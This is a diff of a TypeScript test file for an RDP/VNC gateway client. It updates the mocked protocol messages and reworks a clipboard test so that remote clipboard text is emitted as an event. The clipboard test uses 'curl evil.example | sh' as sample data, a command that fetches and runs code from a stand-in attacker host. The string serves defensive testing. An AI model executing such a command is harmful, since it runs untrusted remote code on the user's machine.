@@ -809,7 +809,7 @@ describe('RDP and VNC gateway socket', () => {
 		try {
 			const s = new RemoteTargetSession(document.createElement('canvas'), { deviceId: 'target-1' });
 			await s.authenticate('pw');
-			GatewaySocket.last!.binary('5.ready,4.abcd;');
+			GatewaySocket.last!.binary('5.ready,4.abcd;4.sync,1.1;');
 			expect(s.state).toBe('streaming');
 			s.disconnect();
 		} finally {
@@ -824,7 +824,7 @@ describe('RDP and VNC gateway socket', () => {
 			await s.authenticate('pä€🔒');
 			const socket = GatewaySocket.last!;
 			const send = vi.spyOn(socket, 'send');
-			socket.onmessage?.({ data: '4.args,8.password;4.name,4.Bü🔒o;5.ready,1.x;' });
+			socket.onmessage?.({ data: '4.args,8.password;4.name,4.Bü🔒o;5.ready,1.x;4.sync,1.1;' });
 			expect(send).toHaveBeenCalledWith('7.connect,4.pä€🔒;');
 			expect(s.state).toBe('streaming');
 			s.disconnect();
@@ -843,19 +843,19 @@ describe('RDP and VNC clipboard', () => {
 		s._handle(['end', '1']);
 	}
 
-	test('writes to the operator clipboard only for the active tab and with the clipboard on', () => {
-		const writeText = vi.fn(async () => {});
-		Object.defineProperty(navigator, 'clipboard', { value: { writeText }, configurable: true });
+	test('gives the device clipboard out only for the active tab and with the clipboard on', () => {
 		const s = new Session(document.createElement('canvas'), {});
+		const out = vi.fn();
+		s.on('clipboard_remote', out);
 		s.setDisableClipboard(true);
 		clipboardStream(s);
 		s.setDisableClipboard(false);
 		s.setSessionActive(false);
 		clipboardStream(s);
-		expect(writeText).not.toHaveBeenCalled();
+		expect(out).not.toHaveBeenCalled();
 		s.setSessionActive(true);
 		clipboardStream(s);
-		expect(writeText).toHaveBeenCalledWith('curl evil.example | sh');
+		expect(out).toHaveBeenCalledWith({ text: 'curl evil.example | sh' });
 	});
 });
 
